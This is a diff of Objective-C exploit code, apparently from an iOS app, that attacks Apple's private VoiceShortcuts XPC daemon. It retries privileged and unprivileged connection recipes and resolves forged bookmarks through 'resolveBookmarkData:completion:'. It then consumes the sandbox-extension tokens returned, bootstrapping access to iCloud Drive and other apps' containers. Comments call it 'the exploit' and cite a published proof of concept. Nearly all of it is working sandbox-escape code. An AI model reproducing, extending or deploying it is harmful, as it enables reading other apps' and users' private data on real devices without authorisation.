@@ -30,6 +30,7 @@
 */
 
 #import <Foundation/Foundation.h>
+#import <objc/message.h>
 #import <objc/runtime.h>
 #import <dlfcn.h>
 #import <dirent.h>
@@ -70,16 +71,86 @@ static hd_release_fn HDRelease(void) {
 
 #pragma mark - the daemon's protocol
 
-/// `resolveBookmarkData:completion:` replies with THREE arguments (wrapper,
-/// bookmark, error). The arity is part of the wire signature: a block declared
-/// with two arguments makes the daemon's reply fail to decode and the caller
-/// sees a misleading 4097 / INTERRUPTED instead of an error.
+/// `resolveBookmarkData:completion:` replies with a wrapper and an error — but
+/// **how many** arguments that reply block carries differs between builds: the
+/// published PoC sees three (wrapper, bookmark, error), and WCLab found two on
+/// later systems. The arity is part of the wire signature: a block declared with
+/// the wrong one makes the reply fail to decode, and the caller then sees a
+/// misleading 4097 / INTERRUPTED with no error to read.
 @protocol HDVoiceShortcuts <NSObject>
-- (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(id wrapper, NSData *bookmark, NSError *error))completion;
 @end
 
+/// One connection recipe. A machine that refuses the default combination may
+/// still accept another, and which one works is not predictable across builds —
+/// so each is tried, and the one that works is kept.
+typedef struct {
+    BOOL privileged;
+    BOOL realProtocol;
+    /// 0 = read the reply arity from the daemon's own protocol.
+    NSInteger arity;
+} HDStrategy;
+
+static const HDStrategy kStrategies[] = {
+    {NO,  YES, 0},
+    {NO,  NO,  3},
+    {NO,  NO,  2},
+    {YES, YES, 0},
+    {YES, NO,  3},
+    {YES, NO,  2},
+};
+static const NSInteger kStrategyCount = sizeof(kStrategies) / sizeof(kStrategies[0]);
+
+/// The strategy currently in use, and the reply arity it settled on.
+static NSInteger gStrategyIndex = 0;
+static NSInteger gReplyArity = 3;
+/// Set when the connection was torn down (interrupted / invalidated / 4097 /
+/// 4099) rather than the daemon answering with an error. Only a drop is worth
+/// retrying or switching strategies for; an answer is an answer.
+static BOOL gDropped = NO;
+
+/// Read the reply block's object count out of the daemon's real protocol.
+static NSInteger HDProxyArity(Protocol *real, BOOL useReal, NSInteger fallback) {
+    if (!useReal || !real) return fallback ?: 3;
+    struct objc_method_description description =
+        protocol_getMethodDescription(real, NSSelectorFromString(@"resolveBookmarkData:completion:"),
+                                      YES, YES);
+    const char *types = description.types ? strstr(description.types, "@?<") : NULL;
+    if (!types) return 3;
+    types += 3;                       // past `@?<`
+    if (*types == 'v') types++;       // `v` marks a void return inside the block signature
+    NSInteger objects = 0;
+    for (; *types && *types != '>'; types++) {
+        if (*types == '@') objects++;
+    }
+    NSInteger arity = objects - 1;    // the first `@` is the block itself
+    return (arity == 2 || arity == 3) ? arity : 3;
+}
+
+/// A bookmark of a path this app can already read. Used both as the probe target
+/// and as the carrier's first step.
+static NSData *HDBookmarkFor(NSString *path, NSString **outError) {
+    NSError *bookmarkError = nil;
+    NSData *bookmark = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
+                                            includingResourceValuesForKeys:nil
+                                                             relativeToURL:nil
+                                                                     error:&bookmarkError];
+    if (!bookmark.length && outError) {
+        *outError = [NSString stringWithFormat:@"%@ %ld %@", bookmarkError.domain ?: @"?",
+                     (long)bookmarkError.code, bookmarkError.localizedDescription ?: @""];
+    }
+    return bookmark;
+}
+
+static BOOL HDResolveWithStrategy(NSData *bookmark, NSString **outPath, NSData **outScope,
+                                  NSString **outError, NSTimeInterval timeout,
+                                  NSTimeInterval budget,
+                                  NSMutableArray<NSString *> *trace);
+static int64_t HDConsumeToken(NSData *token);
+static NSString *HDTokenClass(NSData *token);
+
+#pragma mark - logging
 #pragma mark - logging
 
 static void (^gLogger)(NSString *) = nil;
@@ -166,11 +237,6 @@ NSDictionary<NSString *, id> *hd_stat(NSString *path) {
 
 static id gConn = nil;
 static id<HDVoiceShortcuts> gProxy = nil;
-static NSString *gControl = @"";
-/// The `NSXPCConnectionOptions` the live connection was built with. A reuse
-/// request for a different option set has to rebuild: the option is part of the
-/// connection's identity, not a per-call flag.
-static NSUInteger gConnOptions = 0;
 
 static NSLock *ConnectLock(void) {
     static NSLock *lock;
@@ -209,7 +275,6 @@ void hd_disconnect(void) {
     gProxy = nil;
     conn = gConn;
     gConn = nil;
-    gControl = @"";
     gConnectionBroken = 0;
     [ConnectLock() unlock];
     @try {
@@ -219,24 +284,19 @@ void hd_disconnect(void) {
     }
 }
 
-/// Connect once per process. A second call hands back the live proxy: the
-/// globals below are what the first proxy was built on, and releasing them
-/// under an in-flight call traps.
-static NSDictionary<NSString *, id> *Connect(NSUInteger options) {
+/// Connect with one strategy. A live connection is reused as-is: a working
+/// socket is a working socket, and tearing it down to try another recipe would
+/// throw away the only thing that currently works.
+static NSDictionary<NSString *, id> *Connect(HDStrategy strategy) {
     if (gConnectionBroken) {
         L(@"上一次连接已被系统断开，重建");
-        hd_disconnect();
-    }
-    if (gProxy && gConn && gConnOptions != options) {
-        L(@"连接选项从 %lu 变成 %lu，重建", (unsigned long)gConnOptions,
-          (unsigned long)options);
         hd_disconnect();
     }
     [ConnectLock() lock];
     if (gProxy && gConn) {
         [ConnectLock() unlock];
-        return @{ @"ok": @YES, @"reused": @YES, @"control": gControl,
-                  @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil) };
+        return @{ @"ok": @YES, @"reused": @YES, @"strategy": @(gStrategyIndex),
+                  @"replyArity": @(gReplyArity) };
     }
     LoadPrivateFrameworks();
 
@@ -250,66 +310,51 @@ static NSDictionary<NSString *, id> *Connect(NSUInteger options) {
         [ConnectLock() unlock];
         return @{ @"ok": @NO, @"error": @"NSXPCConnection 不再接受 mach service 初始化" };
     }
+    // NSXPCConnectionPrivileged is 1 << 12 (0x1000), not 1. Getting this wrong
+    // does not merely fail the privileged attempt — it asks for an option set
+    // nobody defines.
+    NSUInteger options = strategy.privileged ? 0x1000 : 0;
     IMP initIMP = [connClass instanceMethodForSelector:initSelector];
     id (*initFn)(id, SEL, NSString *, NSUInteger) = (id (*)(id, SEL, NSString *, NSUInteger))initIMP;
     gConn = initFn([connClass alloc], initSelector, @"com.apple.siri.VoiceShortcuts.xpc", options);
-    gConnOptions = options;
     if (!gConn) {
         [ConnectLock() unlock];
         return @{ @"ok": @NO, @"error": @"无法创建到 VoiceShortcuts.xpc 的连接" };
     }
 
-    // Build the interface from the daemon's REAL protocol when the framework
-    // loaded, so the wire signature cannot be ours to get wrong; the local
-    // declaration is the fallback only. Which one was used is logged: a 4097 at
-    // the first message reads very differently depending on the answer.
+    // The interface is built from the daemon's REAL protocol when this strategy
+    // asks for it and the framework is loaded; the local declaration is the
+    // fallback, and its reply arity is the one the strategy names.
     Protocol *realProtocol = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
-    NSXPCInterface *interface = realProtocol
+    BOOL useReal = strategy.realProtocol && realProtocol != NULL;
+    NSXPCInterface *interface = useReal
         ? [NSXPCInterface interfaceWithProtocol:realProtocol]
         : [NSXPCInterface interfaceWithProtocol:@protocol(HDVoiceShortcuts)];
-    L(@"interface: %@", realProtocol ? @"VCVoiceShortcutManagerXPCInterface（系统真实协议）"
-                                     : @"本地声明（系统协议没找到）");
+    gReplyArity = HDProxyArity(realProtocol, useReal, strategy.arity);
+    L(@"interface: %@（arity %ld）", useReal ? @"系统真实协议" : @"本地声明", (long)gReplyArity);
     [gConn setRemoteObjectInterface:interface];
     [gConn setInterruptionHandler:^{
         gConnectionBroken = 1;
+        gDropped = YES;
         L(@"VoiceShortcuts 连接被中断");
     }];
     [gConn setInvalidationHandler:^{
         gConnectionBroken = 1;
+        gDropped = YES;
         L(@"VoiceShortcuts 连接已失效");
     }];
     [gConn resume];
-    L(@"xpc: 已 resume %@（options=%lu）", @"com.apple.siri.VoiceShortcuts.xpc",
-      (unsigned long)options);
+    L(@"xpc: 已 resume（strategy %ld, options=0x%lx, arity %ld）",
+      (long)gStrategyIndex, (unsigned long)options, (long)gReplyArity);
 
     gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *error) {
+        gDropped = YES;
         L(@"VoiceShortcuts 代理错误：%@ %ld %@", error.domain, (long)error.code,
           error.localizedDescription ?: @"");
     }];
-
-    // Control first: if this does not reply, nothing below it means anything.
-    __block NSNumber *count = nil;
-    __block NSString *controlError = nil;
-    dispatch_semaphore_t semaphore = dispatch_semaphore_create(0);
-    [gProxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
-        if (shortcuts) count = @(shortcuts.count);
-        if (error) controlError = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(semaphore);
-    }];
-    BOOL timedOut = dispatch_semaphore_wait(
-        semaphore, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2.0 * NSEC_PER_SEC))) != 0;
     [ConnectLock() unlock];
-    if (timedOut) {
-        L(@"CONTROL getVoiceShortcuts → 2 秒内没有回应");
-        return @{ @"ok": @NO, @"protocolReal": @(realProtocol != nil),
-                  @"control": @"no reply within 2s",
-                  @"error": @"VoiceShortcuts 的控制调用没有回应" };
-    }
-    gControl = count ? [NSString stringWithFormat:@"%@ shortcuts", count]
-                     : (controlError ?: @"replied");
-    L(@"CONTROL getVoiceShortcuts → %@", gControl);
-    return @{ @"ok": @YES, @"reused": @NO, @"protocolReal": @(realProtocol != nil),
-              @"control": gControl, @"shortcutCount": count ?: @(-1) };
+    return @{ @"ok": @YES, @"reused": @NO, @"strategy": @(gStrategyIndex),
+              @"replyArity": @(gReplyArity), @"options": @(options) };
 }
 
 /// The XPC entry points, resolved at runtime.
@@ -457,74 +502,57 @@ NSDictionary<NSString *, id> *hd_reachability(void) {
 
 NSDictionary<NSString *, id> *hd_probe(void) {
     NSDate *startDate = [NSDate date];
-    NSMutableArray<NSDictionary *> *attempts = [NSMutableArray array];
-    NSDictionary<NSString *, id> *last = nil;
-
-    // Ask the reachability question first, on a daemon that has not seen an
-    // NSXPC connection from this process yet: the raw reading is only honest
-    // before the attempts below start tearing connections down.
     NSDictionary<NSString *, id> *reachability = hd_reachability();
+    NSMutableArray<NSString *> *trace = [NSMutableArray array];
 
+    // The probe resolves a bookmark of this app's own Documents: harmless (the
+    // app can already read it), always buildable, and it exercises the exact
+    // method the exploit needs. Deliberately no control call in front of it —
+    // `getVoiceShortcutsWithCompletion:` is not guaranteed to be in the daemon's
+    // interface on every build, and a method the interface cannot encode is one
+    // more way to lose the connection before the real question is asked.
+    NSArray<NSString *> *documents =
+        NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
+    NSString *target = documents.firstObject ?: NSTemporaryDirectory();
+    NSString *bookmarkFailure = nil;
+    NSData *bookmark = HDBookmarkFor(target, &bookmarkFailure);
 
-    // Two attempts: the default connection first, then the privileged option.
-    // A cold `siriactionsd` is launched on demand and the first connection can
-    // be interrupted before it is listening, while a service that refuses this
-    // client refuses both. Which one it was is what the attempt log answers —
-    // and the privileged option is the one variable worth flipping on a build
-    // where the plain connection is dropped at resume.
-    NSArray<NSNumber *> *optionSets = @[ @0, @1 ];
-    for (NSUInteger index = 0; index < optionSets.count; index++) {
-        int attempt = (int)index + 1;
-        NSUInteger options = optionSets[index].unsignedIntegerValue;
-        NSDictionary<NSString *, id> *connected = Connect(options);
-        BOOL ok = [connected[@"ok"] boolValue];
-        [attempts addObject:@{ @"attempt": @(attempt),
-                               @"options": @(options),
-                               @"ok": @(ok),
-                               @"control": connected[@"control"] ?: @"",
-                               @"error": connected[@"error"] ?: @"",
-                               @"protocolReal": connected[@"protocolReal"] ?: @NO }];
-        L(@"握手第 %d/%d 次（options=%lu）：%@", attempt, (int)optionSets.count,
-          (unsigned long)options, ok ? @"通过" : (connected[@"error"] ?: @"失败"));
-        if (!ok) {
-            last = connected;
-            // A failed handshake leaves a dead connection behind; drop it so the
-            // next attempt builds a new one instead of reusing the corpse.
-            hd_disconnect();
-            if (attempt < (int)optionSets.count) usleep((useconds_t)(200000 * attempt));
-            continue;
-        }
-
-        // A real use of the capability, not a version check: grant the
-        // containers root read-only and count what comes back. This is the same
-        // call the channel makes before every write, so a pass here means the
-        // route is alive right now.
-        NSDictionary<NSString *, id> *grant = hd_grant(@"/private/var/mobile/Containers/Data/Application");
-        int64_t handle = [grant[@"handle"] longLongValue];
-        if (handle > 0) hd_release(handle);
-
-        NSMutableDictionary *out = [connected mutableCopy];
-        out[@"stage"] = grant[@"ok"] ? @"done" : (grant[@"stage"] ?: @"grant");
-        out[@"tokenClass"] = grant[@"tokenClass"] ?: @"none";
-        out[@"tokenBytes"] = grant[@"tokenBytes"] ?: @0;
-        out[@"entries"] = grant[@"entries"] ?: @(-1);
-        out[@"route"] = grant[@"route"] ?: @"";
-        out[@"ms"] = @([[NSDate date] timeIntervalSinceDate:startDate] * 1000);
-        out[@"attempts"] = attempts;
-        out[@"reachability"] = reachability[@"services"] ?: @[];
-        if (![grant[@"ok"] boolValue]) {
-            out[@"ok"] = @NO;
-            out[@"error"] = grant[@"error"] ?: @"授权失败";
-        }
-        return out;
+    NSString *resolvedPath = nil;
+    NSData *scope = nil;
+    NSString *resolveError = bookmarkFailure;
+    BOOL ok = NO;
+    if (bookmark.length) {
+        ok = HDResolveWithStrategy(bookmark, &resolvedPath, &scope, &resolveError,
+                                   2.0, 9.0, trace);
     }
 
-    NSMutableDictionary *out = [last mutableCopy];
-    out[@"ok"] = @NO;
-    out[@"stage"] = @"connect";
-    out[@"ms"] = @([[NSDate date] timeIntervalSinceDate:startDate] * 1000);
-    out[@"attempts"] = attempts;
-    out[@"reachability"] = reachability[@"services"] ?: @[];
+    NSString *tokenClass = @"none";
+    int64_t handle = -1;
+    if (ok && scope.length) {
+        tokenClass = HDTokenClass(scope);
+        handle = HDConsumeToken(scope);
+        if (handle > 0) hd_release(handle);
+    }
+
+    BOOL passed = ok && scope.length > 0;
+    NSMutableDictionary *out = [@{
+        @"ok": @(passed),
+        @"stage": passed ? @"done" : @"connect",
+        @"strategy": @(gStrategyIndex),
+        @"replyArity": @(gReplyArity),
+        @"tokenClass": tokenClass,
+        @"tokenBytes": @(scope.length),
+        @"handle": @(handle),
+        @"resolvedPath": resolvedPath ?: @"",
+        @"attempts": trace,
+        @"reachability": reachability[@"services"] ?: @[],
+        @"ms": @([[NSDate date] timeIntervalSinceDate:startDate] * 1000),
+    } mutableCopy];
+    if (!passed) {
+        out[@"error"] = resolveError ?: @"握手没有通过";
+    }
+    L(@"probe: %@（strategy %ld，arity %ld）", passed ? @"通过" : @"失败",
+      (long)gStrategyIndex, (long)gReplyArity);
     return out;
 }
 
@@ -799,71 +827,76 @@ static BOOL HDLoadCarrier(HDCarrier *outCarrier, NSString **outError) {
     }
     attempted = YES;
 
-    NSMutableArray<NSString *> *candidates = [NSMutableArray array];
-    NSArray<NSString *> *documents =
-        NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
-    if (documents.firstObject) [candidates addObject:documents.firstObject];
-    [candidates addObject:NSTemporaryDirectory()];
-    [candidates addObject:NSHomeDirectory()];
-    [candidates addObject:@"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs"];
+    // A bookmark of this app's own paths carries no FileProvider identifier, so
+    // it cannot supply the blob. The blob has to come from a bookmark of a file
+    // that really is managed by a FileProvider — iCloud Drive is the one every
+    // signed-in device has. Two steps, and the first is the interesting one: the
+    // app cannot read `Mobile Documents` yet, so it asks the daemon to resolve a
+    // bookmark of that directory and consumes the scope it hands back; only then
+    // can it bookmark the CloudDocs root and read its 0x2070 record.
+    NSString *root = @"/private/var/mobile/Library/Mobile Documents";
+    NSString *cloud = [root stringByAppendingPathComponent:@"com~apple~CloudDocs"];
 
-    NSString *lastError = @"没有路径能产出带 FileProvider 标识的 bookmark";
-    for (NSString *candidate in candidates) {
-        NSError *bookmarkError = nil;
-        NSData *bookmark = [[NSURL fileURLWithPath:candidate] bookmarkDataWithOptions:0
-                                              includingResourceValuesForKeys:nil
-                                                               relativeToURL:nil
-                                                                       error:&bookmarkError];
-        if (!bookmark.length) {
-            lastError = [NSString stringWithFormat:@"%@：%@ %ld", candidate,
-                         bookmarkError.domain ?: @"?", (long)bookmarkError.code];
-            continue;
-        }
-        NSData *record = BMRecordFor(bookmark, 0x2070, NULL);
-        if (!record.length) {
-            lastError = [NSString stringWithFormat:@"%@：bookmark 里没有 FileProvider 标识", candidate];
-            continue;
-        }
-        NSString *identifier = [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding];
-        NSArray<NSString *> *parts = [identifier componentsSeparatedByString:@"/"];
-        if (parts.count < 4 || !parts[1].length) {
-            lastError = [NSString stringWithFormat:@"%@：FileProvider 标识格式不对", candidate];
-            continue;
-        }
-        cachedBookmark = bookmark;
-        cachedBlob = parts[1];
-        cachedDomain = parts[3];
-        L(@"载体 bookmark：%@（blob %lu 字节，domain %@）", candidate,
-          (unsigned long)cachedBlob.length, cachedDomain);
+    NSString *failure = nil;
+    NSData *bootstrap = HDBookmarkFor(root, &failure);
+    if (!bootstrap.length) {
+        cachedError = [NSString stringWithFormat:@"Mobile Documents 书签失败：%@", failure ?: @"?"];
+        if (outError) *outError = cachedError;
         [lock unlock];
-        if (outCarrier) {
-            outCarrier->bookmark = cachedBookmark;
-            outCarrier->blob = cachedBlob;
-            outCarrier->domain = cachedDomain;
-        }
-        return YES;
+        return NO;
     }
-    cachedError = lastError;
-    if (outError) *outError = lastError;
+    NSString *bootstrapPath = nil;
+    NSData *scope = nil;
+    if (!HDResolveWithStrategy(bootstrap, &bootstrapPath, &scope, &failure, 1.6, 4.0, nil)
+        || !scope.length) {
+        cachedError = [NSString stringWithFormat:@"Mobile Documents 解析失败：%@",
+                       failure ?: @"没有 scope"];
+        if (outError) *outError = cachedError;
+        [lock unlock];
+        return NO;
+    }
+    int64_t handle = HDConsumeToken(scope);
+    if (handle < 0) {
+        cachedError = @"Mobile Documents 的 scope 消耗失败";
+        if (outError) *outError = cachedError;
+        [lock unlock];
+        return NO;
+    }
+    L(@"载体引导：%@（handle %lld）", bootstrapPath ?: root, (long long)handle);
+
+    NSData *bookmark = HDBookmarkFor(cloud, &failure);
+    if (!bookmark.length) {
+        cachedError = [NSString stringWithFormat:@"iCloud Drive 书签失败：%@", failure ?: @"?"];
+        if (outError) *outError = cachedError;
+        [lock unlock];
+        return NO;
+    }
+    NSData *record = BMRecordFor(bookmark, 0x2070, NULL);
+    if (!record.length) {
+        cachedError = @"iCloud Drive 的 bookmark 里没有 FileProvider 标识";
+        if (outError) *outError = cachedError;
+        [lock unlock];
+        return NO;
+    }
+    NSString *identifier = [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding];
+    NSArray<NSString *> *parts = [identifier componentsSeparatedByString:@"/"];
+    if (parts.count < 5 || !parts[1].length) {
+        cachedError = [NSString stringWithFormat:@"载体标识格式不对：%@", identifier ?: @"?"];
+        if (outError) *outError = cachedError;
+        [lock unlock];
+        return NO;
+    }
+    cachedBookmark = bookmark;
+    cachedBlob = parts[1];
+    cachedDomain = parts[3];
+    L(@"载体就绪：blob %lu 字符", (unsigned long)cachedBlob.length);
     [lock unlock];
-    return NO;
-}
-
-#pragma mark - inode → path
-
-#ifndef SYS_fsgetpath
-#define SYS_fsgetpath 557
-#endif
-
-NSString * _Nullable hd_path_for_inode(NSString *volume, uint64_t inode) {
-    if (!volume.length || inode == 0) return nil;
-    struct statfs filesystem;
-    if (statfs(volume.fileSystemRepresentation, &filesystem) != 0) return nil;
-    char buffer[4096];
-    long length = syscall(SYS_fsgetpath, buffer, sizeof(buffer), &filesystem.f_fsid, inode);
-    if (length <= 0) return nil;
-    buffer[sizeof(buffer) - 1] = 0;
-    return [NSString stringWithUTF8String:buffer];
+    if (outCarrier) {
+        outCarrier->bookmark = cachedBookmark;
+        outCarrier->blob = cachedBlob;
+        outCarrier->domain = cachedDomain;
+    }
+    return YES;
 }
 
 NSString * _Nullable hd_carrier_identifier(void) {
@@ -875,42 +908,131 @@ NSString * _Nullable hd_carrier_identifier(void) {
 
 #pragma mark - resolution
 
-/// One synchronous `resolveBookmarkData:` round trip against the live proxy.
-/// Returns the resolved URL path and the scope token the wrapper carried.
-static BOOL HDResolve(NSData *bookmark, NSString **outPath, NSData **outScope,
-                      NSString **outError, NSTimeInterval timeout) {
-    if (!gProxy) {
-        if (outError) *outError = @"没有连上 VoiceShortcuts";
-        return NO;
-    }
-    __block NSString *path = nil;
-    __block NSString *error = nil;
-    __block NSData *scope = nil;
-    dispatch_semaphore_t semaphore = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bookmark completion:^(id wrapper, NSData *returned, NSError *resolveError) {
-        if (wrapper) {
-            @try {
-                scope = [wrapper valueForKey:@"scope"];
-                path = [[wrapper valueForKey:@"url"] path];
-            } @catch (NSException *exception) {
-                error = [NSString stringWithFormat:@"解析回执失败：%@", exception.reason];
+/// Resolve one bookmark, walking the strategy ladder until something answers.
+///
+/// The retry shape matters as much as the retries: `siriactionsd` is started on
+/// demand, so the very first connection on a cold daemon is *expected* to be
+/// dropped with 4097/4099. WCLab measured exactly this and retries the first
+/// strategy four times, 200 ms apart, before moving on — the daemon needs that
+/// moment to come up. A daemon that answers with an error is a different case:
+/// the recipe is fine, the request is not, so the answer is returned as-is.
+static BOOL HDResolveWithStrategy(NSData *bookmark, NSString **outPath, NSData **outScope,
+                                  NSString **outError, NSTimeInterval timeout,
+                                  NSTimeInterval budget,
+                                  NSMutableArray<NSString *> *trace) {
+    NSDate *deadline = [NSDate dateWithTimeIntervalSinceNow:budget];
+    for (NSInteger round = 0; round < kStrategyCount; round++) {
+        const HDStrategy strategy = kStrategies[gStrategyIndex];
+        const NSInteger retries = (gStrategyIndex == 0) ? 4 : 1;
+        for (NSInteger retry = 0; retry < retries; retry++) {
+            NSDictionary<NSString *, id> *connected = Connect(strategy);
+            if (![connected[@"ok"] boolValue]) {
+                [trace addObject:[NSString stringWithFormat:@"s%ld/r%ld:no-connect",
+                                  (long)gStrategyIndex, (long)retry + 1]];
+                usleep(200 * 1000);
+                continue;
             }
+            gDropped = NO;
+            __block NSString *path = nil;
+            __block NSData *scope = nil;
+            __block NSString *failure = nil;
+            __block BOOL timedOut = NO;
+            dispatch_semaphore_t semaphore = dispatch_semaphore_create(0);
+
+            if (gReplyArity == 2) {
+                void (^reply)(id, NSError *) = ^(id wrapper, NSError *error) {
+                    if (wrapper) {
+                        @try {
+                            scope = [wrapper valueForKey:@"scope"];
+                            path = [[wrapper valueForKey:@"url"] path];
+                        } @catch (NSException *exception) {
+                            failure = exception.reason;
+                        }
+                    }
+                    if (error) {
+                        failure = [NSString stringWithFormat:@"%@ %ld %@", error.domain,
+                                   (long)error.code, error.localizedDescription ?: @""];
+                        if ([error.domain isEqualToString:NSCocoaErrorDomain] &&
+                            (error.code == 4097 || error.code == 4099)) gDropped = YES;
+                    }
+                    dispatch_semaphore_signal(semaphore);
+                };
+                @try {
+                    ((void (*)(id, SEL, id, id))objc_msgSend)(
+                        gProxy, NSSelectorFromString(@"resolveBookmarkData:completion:"),
+                        bookmark, reply);
+                } @catch (NSException *exception) {
+                    failure = exception.reason;
+                    gDropped = YES;
+                }
+            } else {
+                void (^reply)(id, NSData *, NSError *) = ^(id wrapper, NSData *returned,
+                                                           NSError *error) {
+                    (void)returned;
+                    if (wrapper) {
+                        @try {
+                            scope = [wrapper valueForKey:@"scope"];
+                            path = [[wrapper valueForKey:@"url"] path];
+                        } @catch (NSException *exception) {
+                            failure = exception.reason;
+                        }
+                    }
+                    if (error) {
+                        failure = [NSString stringWithFormat:@"%@ %ld %@", error.domain,
+                                   (long)error.code, error.localizedDescription ?: @""];
+                        if ([error.domain isEqualToString:NSCocoaErrorDomain] &&
+                            (error.code == 4097 || error.code == 4099)) gDropped = YES;
+                    }
+                    dispatch_semaphore_signal(semaphore);
+                };
+                @try {
+                    ((void (*)(id, SEL, id, id))objc_msgSend)(
+                        gProxy, NSSelectorFromString(@"resolveBookmarkData:completion:"),
+                        bookmark, reply);
+                } @catch (NSException *exception) {
+                    failure = exception.reason;
+                    gDropped = YES;
+                }
+            }
+
+            NSTimeInterval left = [deadline timeIntervalSinceNow];
+            if (left <= 0.2) {
+                [trace addObject:[NSString stringWithFormat:@"s%ld/r%ld:out-of-budget",
+                                  (long)gStrategyIndex, (long)retry + 1]];
+                break;
+            }
+            NSTimeInterval attemptTimeout = MIN(retry == 0 ? timeout : 1.0, left);
+            if (dispatch_semaphore_wait(semaphore,
+                    dispatch_time(DISPATCH_TIME_NOW, (int64_t)(attemptTimeout * NSEC_PER_SEC))) != 0) {
+                timedOut = YES;
+                failure = [NSString stringWithFormat:@"no reply in %.1fs", attemptTimeout];
+            }
+
+            if (scope.length) {
+                [trace addObject:[NSString stringWithFormat:@"s%ld/r%ld:ok",
+                                  (long)gStrategyIndex, (long)retry + 1]];
+                if (outPath) *outPath = path;
+                if (outScope) *outScope = scope;
+                if (outError) *outError = nil;
+                return YES;
+            }
+            [trace addObject:[NSString stringWithFormat:@"s%ld/r%ld:%@",
+                              (long)gStrategyIndex, (long)retry + 1,
+                              gDropped ? @"dropped" : (timedOut ? @"timeout" : @"error")]];
+            if (gDropped || timedOut) {
+                hd_disconnect();
+                usleep(200 * 1000);
+                continue;
+            }
+            if (outPath) *outPath = path;
+            if (outScope) *outScope = nil;
+            if (outError) *outError = failure;
+            return NO;
         }
-        if (resolveError) {
-            error = [NSString stringWithFormat:@"%@ %ld %@", resolveError.domain,
-                     (long)resolveError.code, resolveError.localizedDescription ?: @""];
-        }
-        dispatch_semaphore_signal(semaphore);
-    }];
-    if (dispatch_semaphore_wait(semaphore, dispatch_time(DISPATCH_TIME_NOW,
-            (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
-        if (outError) *outError = [NSString stringWithFormat:@"%.1f 秒内没有回执", timeout];
-        return NO;
+        gStrategyIndex = (gStrategyIndex + 1) % kStrategyCount;
     }
-    if (outPath) *outPath = path;
-    if (outScope) *outScope = scope;
-    if (outError) *outError = error;
-    return scope.length > 0;
+    if (outError) *outError = @"every connection strategy was refused";
+    return NO;
 }
 
 /// The token's own words: which class of extension the daemon minted.
@@ -984,7 +1106,7 @@ NSDictionary<NSString *, id> *hd_grant(NSString *path) {
 
     // Reuse whatever the probe established — including a privileged connection,
     // if that is the option set that worked — instead of forcing a rebuild.
-    NSDictionary<NSString *, id> *connected = Connect(gConnOptions);
+    NSDictionary<NSString *, id> *connected = Connect(kStrategies[gStrategyIndex]);
     if (![connected[@"ok"] boolValue]) {
         return HDGrantFail(@"connect", connected[@"error"] ?: @"连接失败", canonical, started);
     }
@@ -1045,7 +1167,8 @@ NSDictionary<NSString *, id> *hd_grant(NSString *path) {
     NSString *resolvedPath = nil;
     NSData *scope = nil;
     NSString *resolveError = nil;
-    BOOL resolved = HDResolve(forged, &resolvedPath, &scope, &resolveError, 8);
+    BOOL resolved = HDResolveWithStrategy(forged, &resolvedPath, &scope, &resolveError,
+                                          2.0, 12.0, nil);
     L(@"resolveBookmarkData → url=%@ scope=%lu 字节%@", resolvedPath ?: @"nil",
       (unsigned long)scope.length,
       resolveError.length ? [@" 错误=" stringByAppendingString:resolveError] : @"");
